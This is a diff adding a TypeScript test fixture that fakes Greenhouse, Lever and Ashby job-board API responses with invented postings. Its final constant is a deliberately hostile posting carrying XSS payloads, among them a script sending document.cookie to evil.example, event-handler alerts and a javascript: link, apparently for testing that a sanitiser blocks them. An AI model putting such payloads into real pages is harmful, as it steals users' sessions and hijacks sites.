@@ -1,0 +1,90 @@
+/**
+ * Invented job boards in the shape of each provider's public API. The
+ * companies, the postings and the people are made up. A test changes them
+ * to prove what a pull does with each case.
+ */
+
+/** One invented posting, before it takes the shape of a provider. */
+export type FakePosting = {
+  readonly id: string;
+  readonly title: string;
+  readonly place: string;
+  readonly html: string;
+  readonly remote?: boolean;
+};
+
+/** The JSON of `GET boards-api.greenhouse.io/v1/boards/<name>/jobs?content=true`. */
+export function greenhouseJson(name: string, postings: ReadonlyArray<FakePosting>) {
+  return {
+    jobs: postings.map((posting) => ({
+      id: Number(posting.id),
+      internal_job_id: Number(posting.id) + 1,
+      title: posting.title,
+      updated_at: '2026-11-20T09:00:00-05:00',
+      requisition_id: null,
+      location: { name: posting.place },
+      absolute_url: `https://job-boards.greenhouse.io/${name}/jobs/${posting.id}`,
+      language: 'en',
+      metadata: null,
+      // Greenhouse writes the HTML of a posting as entities.
+      content: posting.html
+        .replaceAll('&', '&amp;')
+        .replaceAll('<', '&lt;')
+        .replaceAll('>', '&gt;'),
+      departments: [],
+      offices: [],
+    })),
+    meta: { total: postings.length },
+  };
+}
+
+/** The JSON of `GET api.lever.co/v0/postings/<name>?mode=json`. */
+export function leverJson(name: string, postings: ReadonlyArray<FakePosting>) {
+  return postings.map((posting) => ({
+    id: posting.id,
+    text: posting.title,
+    categories: { location: posting.place, commitment: 'Full-time', team: 'Engineering' },
+    workplaceType: posting.remote ? 'remote' : 'on-site',
+    hostedUrl: `https://jobs.lever.co/${name}/${posting.id}`,
+    applyUrl: `https://jobs.lever.co/${name}/${posting.id}/apply`,
+    description: posting.html,
+    descriptionPlain: posting.html.replaceAll(/<[^>]+>/gu, ''),
+    lists: [
+      { text: 'What you will do', content: '<li>Keep the queue quiet</li><li>Write it down</li>' },
+    ],
+    additional: '',
+    additionalPlain: 'We answer every application.',
+    createdAt: 1_763_600_000_000,
+  }));
+}
+
+/** The JSON of `GET api.ashbyhq.com/posting-api/job-board/<name>`. */
+export function ashbyJson(name: string, postings: ReadonlyArray<FakePosting>) {
+  return {
+    apiVersion: '1',
+    jobs: postings.map((posting) => ({
+      id: posting.id,
+      title: posting.title,
+      location: posting.place,
+      secondaryLocations: [],
+      department: 'Engineering',
+      team: 'Platform',
+      isListed: true,
+      isRemote: posting.remote ?? false,
+      workplaceType: posting.remote ? 'Remote' : 'OnSite',
+      descriptionHtml: posting.html,
+      descriptionPlain: posting.html.replaceAll(/<[^>]+>/gu, ''),
+      publishedAt: '2026-11-19T10:00:00.000+00:00',
+      employmentType: 'FullTime',
+      jobUrl: `https://jobs.ashbyhq.com/${name}/${posting.id}`,
+      applyUrl: `https://jobs.ashbyhq.com/${name}/${posting.id}/application`,
+    })),
+  };
+}
+
+/** A posting with a script, an event handler and a link that must never run or render. */
+export const hostilePosting =
+  '<p onmouseover="alert(1)">Build the <b>ledger</b> service.</p>' +
+  '<script>fetch("https://evil.example/" + document.cookie)</script>' +
+  '<img src=x onerror="alert(2)"><ul><li>Rust &amp; Go</li><li>On call 1 week in 6</li></ul>' +
+  '<style>body{display:none}</style><a href="javascript:alert(3)">Apply</a>';
